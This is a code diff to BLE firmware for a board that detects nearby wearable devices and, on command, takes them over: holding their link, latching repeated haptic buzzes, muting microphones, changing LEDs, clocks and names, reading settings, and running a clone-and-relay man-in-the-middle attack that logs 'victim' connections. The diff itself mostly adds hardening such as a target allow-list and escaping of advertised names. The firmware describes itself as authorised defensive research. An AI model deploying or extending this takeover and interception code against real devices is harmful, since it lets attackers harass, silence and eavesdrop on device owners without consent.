@@ -10,15 +10,16 @@
  *   page can connect, receive a live notification per detection (compact JSON),
  *   and write a command characteristic to act on a target.
  *
- * CENTRAL: on a BUZZ command, it occupies the named target and fires a single
- *   haptic pulse (Omi-family cab1ab96 characteristic), then releases. Full
- *   generic occupy/mirror/relay lives in bugged-out-mitm; this board is the detector
- *   and the trigger.
+ * CENTRAL: on command it occupies a DETECTED target (commands are rejected for any
+ *   address not in the detection table) and, once held, does on-air what the phone
+ *   app can: buzz, mute, LED, mic gain, clock, rename, and read the device's settings
+ *   back, all discovered by characteristic UUID so it adapts across firmware. Full
+ *   generic occupy/mirror/relay (MITM) is folded in from bugged-out-mitm.
  *
- * The signature table below is seeded from firmware/app evidence; it is meant to
- * be regenerated from takeover-poc/sentry/signatures.json as that grows.
+ * The signature table below is regenerated from takeover-poc/sentry/signatures.json.
  *
- * Authorised defensive research. Buzz is ONE pulse per command (never continuous).
+ * Authorised defensive research. Buzz, when latched, is a discrete haptic pulse every
+ * ~1.2s (never a continuous drive).
  */
 #include <zephyr/kernel.h>
 #include <zephyr/device.h>
@@ -183,8 +184,15 @@ static void record_hit(const bt_addr_le_t *addr, int8_t rssi, struct scan_ctx *c
 	struct seen_dev *d = find_seen(addr);
 	bool is_new = false;
 	if (!d) {
-		if (n_seen >= MAX_SEEN) return;   /* table full; keep earliest */
-		d = &seen[n_seen++];
+		if (n_seen < MAX_SEEN) {
+			d = &seen[n_seen++];
+		} else {
+			/* table full: evict the least-recently-seen entry so a flood of spoofed
+			 * addresses cannot permanently blind the detector to new devices. */
+			struct seen_dev *lru = &seen[0];
+			for (int i = 1; i < MAX_SEEN; i++) if (seen[i].last_ms < lru->last_ms) lru = &seen[i];
+			d = lru;
+		}
 		memset(d, 0, sizeof(*d));
 		bt_addr_le_copy(&d->addr, addr);
 		d->first_ms = k_uptime_get();
@@ -265,11 +273,10 @@ static void read_settings(void);   /* read the held device's settings, report ov
 static struct bt_uuid_128 ctrl_char_uuid;
 static uint8_t ctrl_val[32];
 static uint8_t ctrl_len;
-/* If the primary control char is not found, try this one (firmware variants). Used
- * for mute: current firmware has it at 19B10015, pre-2026-09 builds at 19B10014. */
+/* Optional secondary characteristic to try if the primary is not found. Currently
+ * always NULL: the browser picks the right characteristic per firmware from the
+ * read-back, so no blind on-device fallback is needed. */
 static const struct bt_uuid_128 *ctrl_fallback;
-static const struct bt_uuid_128 u_mute_legacy =
-	BT_UUID_INIT_128(BT_UUID_128_ENCODE(0x19B10014,0xe8f2,0x537e,0x4f6c,0xd104768a1214));
 /* When true, a write runs over the CURRENTLY HELD link and does NOT release after;
  * this is how buzz / control writes work once you have taken a device over. */
 static bool hold_write;
@@ -287,6 +294,15 @@ static void buzz_loop_handler(struct k_work *work);
 static K_WORK_DELAYABLE_DEFINE(buzz_loop_work, buzz_loop_handler);
 static void buzz_latch_stop(void) { buzz_latch = false; k_work_cancel_delayable(&buzz_loop_work); }
 
+/* Only act on a target the board has actually detected. Rejects a bystander on the
+ * open command channel from naming an arbitrary BLE address to attack. */
+static bool target_allowed(const bt_addr_le_t *t)
+{
+	if (find_seen(t)) return true;
+	LOG_WRN("command rejected: target not in the detection table");
+	return false;
+}
+
 static void dispatch_cmd(const uint8_t *p, uint16_t len)
 {
 	if (len < 1) return;
@@ -298,15 +314,13 @@ static void dispatch_cmd(const uint8_t *p, uint16_t len)
 			if (mode == 1) { LOG_INF("command: BUZZ latch on (held)"); buzz_latch = true;
 					 held_write_do(ACT_BUZZ); k_work_schedule(&buzz_loop_work, K_MSEC(1200)); }
 			else { LOG_INF("command: BUZZ held target"); held_write_do(ACT_BUZZ); }
-		} else { LOG_INF("command: BUZZ target"); cmd_target(&t, ACT_BUZZ); }
+		} else if (target_allowed(&t)) { LOG_INF("command: BUZZ target"); cmd_target(&t, ACT_BUZZ); }
 	} else if (p[0] == 0x03 && len >= 8) {     /* takeover: occupy and HOLD (off-air to others) */
 		bt_addr_le_t t = {0}; t.type = p[1]; memcpy(t.a.val, &p[2], 6);
-		LOG_INF("command: TAKEOVER (hold) target");
-		cmd_target(&t, ACT_HOLD);
+		if (target_allowed(&t)) { LOG_INF("command: TAKEOVER (hold) target"); cmd_target(&t, ACT_HOLD); }
 	} else if (p[0] == 0x05 && len >= 8) {     /* MITM: occupy + mirror + clone + relay */
 		bt_addr_le_t t = {0}; t.type = p[1]; memcpy(t.a.val, &p[2], 6);
-		LOG_INF("command: MITM target");
-		cmd_target(&t, ACT_MITM);
+		if (target_allowed(&t)) { LOG_INF("command: MITM target"); cmd_target(&t, ACT_MITM); }
 	} else if (p[0] == 0x04) {                 /* release the held target, resume scanning */
 		LOG_INF("command: RELEASE target");
 		cmd_release();
@@ -330,12 +344,16 @@ static void dispatch_cmd(const uint8_t *p, uint16_t len)
 		struct bt_uuid_128 u = BT_UUID_INIT_128(
 			BT_UUID_128_ENCODE(w0, 0xe8f2, 0x537e, 0x4f6c, 0xd104768a1214));
 		ctrl_char_uuid = u;
-		ctrl_fallback = (sel == 0x15) ? &u_mute_legacy : NULL;   /* mute: 0x15 then legacy 0x14 */
+		/* No blind fallback: the browser reads m15 and picks mute (0x15) vs mic-gain-0
+		 * per firmware, so it never sends 0x15 to a legacy device. A 0x15->0x14 fallback
+		 * could write a mute byte into a current device's NAME char on a transient
+		 * discovery miss, so it is deliberately disabled. */
+		ctrl_fallback = NULL;
 		ctrl_len = MIN(vlen, (uint16_t)sizeof(ctrl_val));
 		memcpy(ctrl_val, val, ctrl_len);
 		LOG_INF("command: CONTROL-WRITE sel=0x%02x len=%u", sel, ctrl_len);
-		if (holding_same(&t)) held_write_do(ACT_CTRL);   /* write over the held link, stay held */
-		else cmd_target(&t, ACT_CTRL);                    /* else occupy -> write -> release */
+		if (holding_same(&t)) held_write_do(ACT_CTRL);          /* write over the held link, stay held */
+		else if (target_allowed(&t)) cmd_target(&t, ACT_CTRL);   /* else occupy -> write -> release */
 	} else if (p[0] == 0x08) {                 /* read the held device's settings, report over INFO */
 		LOG_INF("command: READ SETTINGS");
 		read_settings();
@@ -348,11 +366,31 @@ static void dispatch_cmd(const uint8_t *p, uint16_t len)
 	}
 }
 
+/* All commands (BLE GATT write AND the USB console) are marshalled through this
+ * queue and run on the system workqueue, so the USB thread and the BLE callback
+ * context never mutate the GATT state machines concurrently. */
+struct cmd_msg { uint8_t buf[20]; uint16_t len; };
+K_MSGQ_DEFINE(cmd_msgq, sizeof(struct cmd_msg), 8, 4);
+static void cmd_work_handler(struct k_work *w)
+{
+	ARG_UNUSED(w);
+	struct cmd_msg m;
+	while (k_msgq_get(&cmd_msgq, &m, K_NO_WAIT) == 0) dispatch_cmd(m.buf, m.len);
+}
+static K_WORK_DEFINE(cmd_work, cmd_work_handler);
+static void queue_cmd(const uint8_t *p, uint16_t len)
+{
+	struct cmd_msg m; m.len = MIN(len, (uint16_t)sizeof(m.buf));
+	memcpy(m.buf, p, m.len);
+	if (k_msgq_put(&cmd_msgq, &m, K_NO_WAIT) == 0) k_work_submit(&cmd_work);
+	else LOG_WRN("command queue full; dropped");
+}
+
 static ssize_t sentry_cmd_write(struct bt_conn *conn, const struct bt_gatt_attr *attr,
 				const void *buf, uint16_t len, uint16_t offset, uint8_t flags)
 {
 	ARG_UNUSED(conn); ARG_UNUSED(attr); ARG_UNUSED(offset); ARG_UNUSED(flags);
-	dispatch_cmd(buf, len);
+	queue_cmd(buf, len);   /* run on the workqueue, serialised with USB + k_work handlers */
 	return len;
 }
 
@@ -377,14 +415,18 @@ static void sentry_notify_detection(struct seen_dev *d, bool is_new)
 {
 	if (!phone_conn || !det_subscribed) return;
 	char s[BT_ADDR_LE_STR_LEN]; bt_addr_le_to_str(&d->addr, s, sizeof(s));
-	char js[200];
+	char nm[sizeof(d->name)]; size_t ni = 0;   /* escape the advertised name: it is attacker-controlled */
+	for (const char *p = d->name; *p && ni < sizeof(nm) - 1; p++)
+		nm[ni++] = (*p < 32 || *p > 126 || *p == '"' || *p == '\\') ? '.' : *p;
+	nm[ni] = '\0';
+	char js[256];   /* device labels run to ~64 chars; keep JSON valid, never truncated */
 	/* first/last are UTC epoch seconds once the clock is set, else 0 (unknown). */
 	int n = snprintf(js, sizeof(js),
 		"{\"new\":%d,\"dev\":\"%s\",\"addr\":\"%s\",\"name\":\"%s\",\"rssi\":%d,\"scope\":\"%s\",\"n\":%u,\"first\":%u,\"last\":%u}",
-		is_new ? 1 : 0, d->device, s, d->name, d->rssi, scope_str(d->scope), d->count,
+		is_new ? 1 : 0, d->device, s, nm, d->rssi, scope_str(d->scope), d->count,
 		ms_to_epoch(d->first_ms), ms_to_epoch(d->last_ms));
 	if (n <= 0) return;
-	bt_gatt_notify(phone_conn, &sentry_gatt.attrs[2], js, MIN((size_t)n, sizeof(js)));
+	bt_gatt_notify(phone_conn, &sentry_gatt.attrs[2], js, MIN((size_t)n, sizeof(js) - 1));
 }
 
 /* status channel: the board's current mode/target, so the browser can show it.
@@ -538,6 +580,7 @@ static const struct bt_uuid *set_uuids[N_SET] = { &u_gain.uuid, &u_dim.uuid, &u_
 static uint8_t set_raw[N_SET][24];
 static uint8_t set_rawlen[N_SET];
 static int set_cursor;
+static bool set_busy;   /* a read-by-UUID chain is in flight; reject a re-entrant 0x08 */
 static struct bt_gatt_read_params set_rp;
 static void set_read_next(struct bt_conn *conn);
 
@@ -560,7 +603,7 @@ static void sentry_notify_info(void)
 		"{\"gain\":%d,\"dim\":%d,\"mute\":%d,\"m15\":%d,\"charging\":%d,\"batt\":%d,\"codec\":%d,\"name\":\"%s\"}",
 		SV(0), SV(1), mute, m15, SV(3), SV(5), SV(6), nm);
 	#undef SV
-	if (n > 0) bt_gatt_notify(phone_conn, &sentry_gatt.attrs[10], js, MIN((size_t)n, sizeof(js)));
+	if (n > 0) bt_gatt_notify(phone_conn, &sentry_gatt.attrs[10], js, MIN((size_t)n, sizeof(js) - 1));
 }
 static uint8_t set_read_cb(struct bt_conn *conn, uint8_t err, struct bt_gatt_read_params *params,
 			   const void *data, uint16_t length)
@@ -586,10 +629,13 @@ static void set_read_next(struct bt_conn *conn)
 		set_cursor++;   /* read start failed (char absent): skip it */
 	}
 	sentry_notify_info();
+	set_busy = false;   /* chain complete */
 }
 static void read_settings(void)
 {
 	if (!tgt_conn) { LOG_WRN("read settings: take over a device first"); return; }
+	if (set_busy) { LOG_WRN("read settings: already in flight"); return; }   /* no re-entrant 0x08 */
+	set_busy = true;
 	for (int i = 0; i < N_SET; i++) set_rawlen[i] = 0;
 	set_cursor = 0; set_read_next(tgt_conn);
 }
@@ -863,6 +909,7 @@ static void build_mirror(void)
 	for (int s = 0; s < n_svcs; s++) {
 		struct bt_uuid *suuid = &svcs[s].uuid.uuid;
 		if (is_std_service(suuid)) continue;
+		if (ai >= MAX_ATTRS) break;   /* no room for even the primary-service attr: stop */
 		int svc_start = ai;
 		if (adv_svc_uuid[0] == 0 && adv_svc_uuid[1] == 0 && suuid->type == BT_UUID_TYPE_128)
 			memcpy(adv_svc_uuid, svcs[s].uuid.val, 16);
@@ -1071,9 +1118,11 @@ static void connected(struct bt_conn *conn, uint8_t err)
 			led_set(true, false, false);
 			sentry_notify_status();
 		}
-	} else {   /* peripheral: the browser (control, id 0) OR a victim on the clone (id 1) */
+	} else {   /* peripheral: the browser (control, default id) OR a victim on the clone identity */
 		if (err) return;
-		if (info.id == IMPOSTOR_ID) {
+		/* a victim is a connection on the runtime clone identity; compare the actual id,
+		 * not the IMPOSTOR_ID constant, and only once the clone identity exists. */
+		if (impostor_id != BT_ID_DEFAULT && info.id == impostor_id) {
 			victim_conn = bt_conn_ref(conn);
 			LOG_WRN("VICTIM connected to the clone");
 			sentry_notify_status();   /* MITM success: tell the browser a victim is on the clone */
@@ -1090,7 +1139,7 @@ static void disconnected(struct bt_conn *conn, uint8_t reason)
 	if (conn == tgt_conn) {
 		LOG_INF("released target (%u); resume scanning", reason);
 		bt_conn_unref(tgt_conn); tgt_conn = NULL; tgt_act = ACT_NONE;
-		buzz_latch_stop();
+		buzz_latch_stop(); set_busy = false;
 		/* tear down any MITM: stop the clone advert + unregister the mirror */
 		k_work_cancel_delayable(&tgt_disc_work);
 		k_work_cancel_delayable(&mitm_disc_work);
@@ -1183,7 +1232,7 @@ static void usb_target(int idx, uint8_t op)
 	memcpy(&cmd[2], seen[idx].addr.a.val, 6);
 	char s[BT_ADDR_LE_STR_LEN]; bt_addr_le_to_str(&seen[idx].addr, s, sizeof(s));
 	printk("usb: cmd 0x%02x -> [%d] %s %s\n", op, idx, seen[idx].device, s);
-	dispatch_cmd(cmd, 8);
+	queue_cmd(cmd, 8);
 }
 /* control-write to a device index: sel + 1-byte value (demo/test path for the
  * browser's 0x07). F=flash LED, M=mute; the clock-on-target uses the same path. */
@@ -1193,7 +1242,7 @@ static void usb_ctrl(int idx, uint8_t sel, uint8_t val)
 	uint8_t cmd[10]; cmd[0] = 0x07; cmd[1] = seen[idx].addr.type;
 	memcpy(&cmd[2], seen[idx].addr.a.val, 6); cmd[8] = sel; cmd[9] = val;
 	printk("usb: control-write sel 0x%02x val 0x%02x -> [%d] %s\n", sel, val, idx, seen[idx].device);
-	dispatch_cmd(cmd, 10);
+	queue_cmd(cmd, 10);
 }
 static void usb_list(void)
 {
@@ -1222,8 +1271,8 @@ static void usb_cmd_line(char *ln)
 	char c = ln[0];
 	int idx = -1;
 	for (char *q = ln; *q; q++) if (*q >= '0' && *q <= '9') { idx = atoi(q); break; }
-	if (c == 'r') { dispatch_cmd((uint8_t[]){0x04}, 1); printk("usb: release\n"); }
-	else if (c == 'c') { dispatch_cmd((uint8_t[]){0x02}, 1); printk("usb: cleared\n"); }
+	if (c == 'r') { queue_cmd((uint8_t[]){0x04}, 1); printk("usb: release\n"); }
+	else if (c == 'c') { queue_cmd((uint8_t[]){0x02}, 1); printk("usb: cleared\n"); }
 	else if (c == 's') usb_state();
 	else if (c == 'l') usb_list();
 	else if (c == 'm') usb_target(idx, 0x05);
@@ -1231,11 +1280,11 @@ static void usb_cmd_line(char *ln)
 	else if (c == 'b') usb_target(idx, 0x01);
 	else if (c == 'z') {   /* buzz latch ON over the currently-held target */
 		if (tgt_conn) { uint8_t cmd[9] = {0x01, tgt_addr.type};
-			memcpy(&cmd[2], tgt_addr.a.val, 6); cmd[8] = 1; dispatch_cmd(cmd, 9);
+			memcpy(&cmd[2], tgt_addr.a.val, 6); cmd[8] = 1; queue_cmd(cmd, 9);
 			printk("usb: buzz latch on\n"); } else printk("usb: take over first (t N)\n");
 	}
-	else if (c == 'x') { uint8_t cmd[9] = {0x01,0,0,0,0,0,0,0,2}; dispatch_cmd(cmd, 9); printk("usb: buzz latch off\n"); }
-	else if (c == 'i') { dispatch_cmd((uint8_t[]){0x08}, 1); printk("usb: read settings (see log line)\n"); }
+	else if (c == 'x') { uint8_t cmd[9] = {0x01,0,0,0,0,0,0,0,2}; queue_cmd(cmd, 9); printk("usb: buzz latch off\n"); }
+	else if (c == 'i') { queue_cmd((uint8_t[]){0x08}, 1); printk("usb: read settings (see log line)\n"); }
 	else if (c == 'J') usb_ctrl(idx, 0x12, 0x00);   /* mic gain 0 = hardware mute (pre-mute firmware) */
 	else if (c == 'K') usb_ctrl(idx, 0x12, 0x06);   /* mic gain 6 = default (unmute) */
 	else if (c == 'F') usb_ctrl(idx, 0x11, 0x00);   /* flash/LED target index (ledDim full) */
@@ -1245,7 +1294,7 @@ static void usb_cmd_line(char *ln)
 	else if (c == 'T') {   /* T<epoch>: set the board wall clock (backstop for the browser's 0x06) */
 		if (idx > 0) {
 			uint8_t cmd[5] = {0x06}; sys_put_le32((uint32_t)idx, &cmd[1]);
-			dispatch_cmd(cmd, 5); printk("usb: clock set to epoch %d\n", idx);
+			queue_cmd(cmd, 5); printk("usb: clock set to epoch %d\n", idx);
 		} else printk("usb: usage T<epoch_seconds>\n");
 	}
 	else if (c == 'h' || c == '?')
